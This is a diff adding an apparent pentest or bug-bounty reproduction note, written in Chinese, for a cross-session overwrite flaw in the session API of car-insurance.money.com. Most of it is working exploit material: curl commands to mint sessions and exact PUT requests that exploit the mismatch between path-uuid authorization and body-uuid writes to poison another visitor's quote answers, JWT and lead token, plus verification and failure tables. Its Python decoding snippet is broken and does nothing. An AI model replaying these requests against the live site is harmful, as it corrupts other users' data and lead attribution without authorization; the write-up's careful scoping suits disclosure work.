@@ -1,0 +1,93 @@
+# car-insurance.money.com  PUT /api/sessions/{uuid} 跨会话覆写
+
+## 0. 结论
+`PUT /api/sessions/{uuid}` 存在两套对象来源：
+- 授权判断：路径 `{uuid}` 只与 `Cookie: session.uuid=<HS256 JWT>` 的 `payload.uuid` 比对；
+- 写入目标：取请求体 `arrival.uuid`，与路径/Cookie 无关。
+
+=> 持任意匿名会话 B，用**自己**的 uuid 当路径通过校验，body.arrival.uuid 指向受害会话 A，即可 200 覆写 A 的全部会话字段（answers、arrival.attributes.jwt、leadidToken）。
+读方向 GET 仍校验 uuid 一致（403/404），因此本条只解决"写/投毒"。
+
+## 1. 前置
+- 目标为 EverQuote/Ocelot 系保险比价前端（car-insurance 站点）。
+- 匿名 `GET /` 即下发 `Set-Cookie: session.uuid=<HS256 JWT>`，payload 仅 `{"uuid":"...","iat":...}`，**无 exp、无租户**。
+- 需要目标会话 uuid。uuid 不可枚举（v4 随机），验证时用自建两个会话互相打即可，不要遍历。
+- 本机有系统代理时加 `--noproxy '*'`。
+
+## 2. 取两个匿名会话
+```bash
+# 会话 A（模拟受害侧）
+curl -sS --noproxy '*' -D hdrA.txt -o /dev/null https://car-insurance.money.com/
+grep -i 'set-cookie' hdrA.txt        # session.uuid=<JWT_A>
+
+# 会话 B（攻击者侧）
+curl -sS --noproxy '*' -D hdrB.txt -o /dev/null https://car-insurance.money.com/
+grep -i 'set-cookie' hdrB.txt        # session.uuid=<JWT_B>
+
+# 解 JWT payload 拿 uuid
+python3 - <<'EOF'
+import base64,json
+for name in ("JWT_A","JWT_B"):
+    t=open("tok.txt")  # 替换为实际取值
+EOF
+# 手工：base64url 解码第二段即可，payload={"uuid":"<U1|U2>","iat":...}
+```
+
+## 3. 阴性对照：路径 uuid 与 cookie 不一致 → 403
+```http
+PUT /api/sessions/<U1> HTTP/2
+Host: car-insurance.money.com
+Cookie: session.uuid=<JWT_B>
+Content-Type: application/json
+
+{"arrival":{"uuid":"<U1>","attributes":{"jwt":"<JWT_B>"}},"answers":{"zip":"00000"}}
+
+HTTP/2 403
+{"message":"Forbidden"}
+```
+说明服务端**有**归属校验意图，只是校验对象选错了（校验路径，不校验 body）。
+
+## 4. 绕过：路径用自己的 U2，body 指向 U1
+```http
+PUT /api/sessions/<U2> HTTP/2
+Host: car-insurance.money.com
+Cookie: session.uuid=<JWT_B>
+Content-Type: application/json
+
+{"arrival":{"uuid":"<U1>","attributes":{"jwt":"<JWT_B>","leadidToken":"poison20285"}},"answers":{"zip":"99999"}}
+
+HTTP/2 200    # 324B
+{"uuid":"<U1>", "answers":{"zip":"99999"}, ...}
+```
+响应里回显的 uuid 是 `<U1>`，不是路径上的 `<U2>` —— 这就是"写入目标取 body"的直接证据。
+
+## 5. 确证写入落点
+```http
+GET /api/sessions/<U2> HTTP/2
+Cookie: session.uuid=<JWT_B>
+→ 404 {"message":"No session found with id: <U2>"}      # 没写到路径对象
+
+GET /api/sessions/<U1> HTTP/2
+Cookie: session.uuid=<JWT_A>
+→ 200
+  answers.zip                    = 99999        (原 94105)
+  arrival.attributes.leadidToken = poison20285   (原 probe20285)
+  arrival.attributes.jwt         = <JWT_B>
+```
+
+## 6. 回滚（必做）
+用 JWT_A 对 `/api/sessions/<U1>` 再 PUT 一次原值，回读确认 zip=94105 等已恢复。
+
+## 7. 判据与常见失败
+| 现象 | 含义 |
+|---|---|
+| 200 且响应 uuid == U1 + A 的凭据读到被改内容 | 跨会话写成立（两条都要满足） |
+| 403 Forbidden | 路径 uuid ≠ cookie JWT payload.uuid —— 必须把自己的 uuid 放路径 |
+| 404 No session found | body.arrival.uuid 与路径不一致，写入落到 body 指定对象 |
+| 401 | JWT 被改动/重签（HS256 验签正常） |
+| GET 他人会话 403 | 读方向另有 uuid 一致校验，本条不覆盖 |
+
+## 8. 影响边界（勿夸大）
+- 建立：跨会话**写**，可投毒 answers（报价问卷答案）与 arrival.attributes.jwt / leadidToken，污染对接方的 lead 归因与后续报价匹配。
+- 未建立：跨会话**读**（GET 403/404）；未建立任意用户数据导出、后台进入、资金链路改写。
+- 与 `ocelot-arrivals-anon-jwt-visitor-attribution-forgery`（id 695）的关系：该条 §5 把 "PUT /api/sessions/<他人uuid> → 403" 记为写入面证否；本条是对它的绕过，结论应更正为"写可达、读不可达"。
